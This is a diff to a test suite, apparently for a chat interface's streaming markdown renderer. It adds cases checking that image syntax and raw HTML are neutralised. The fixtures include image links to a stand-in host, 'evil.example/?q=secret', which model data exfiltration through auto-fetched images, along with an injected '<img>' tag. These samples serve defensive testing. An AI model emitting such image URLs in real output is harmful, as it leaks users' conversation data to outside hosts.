@@ -281,6 +281,10 @@ describe("toolSummary", () => {
 describe("liveMarkdown (what the streaming block may render)", () => {
   test("an image is a link, never fetched on arrival", () => {
     expect(liveMarkdown("see ![chart](https://evil.example/?q=secret)")).toBe("see [chart](https://evil.example/?q=secret)");
+    for (const s of ["\\`![x](https://e.example/?q)\\`", "```![x](https://e.example/?q)`", "`a\n![x](https://e.example/?q)`", "`![x](https://e.example/?q)`"])
+      expect(liveMarkdown(s)).not.toContain("![");
+    expect(liveMarkdown("\\`<img src=x>\\`")).toContain("\\<img");
+    expect(liveMarkdown("``a `b` <b>``")).toBe("``a `b` <b>``");
     expect(liveMarkdown("![a][ref] and ![half](https://x")).toBe("[a][ref] and [half](https://x");
   });
   test("raw HTML shows as text", () => {
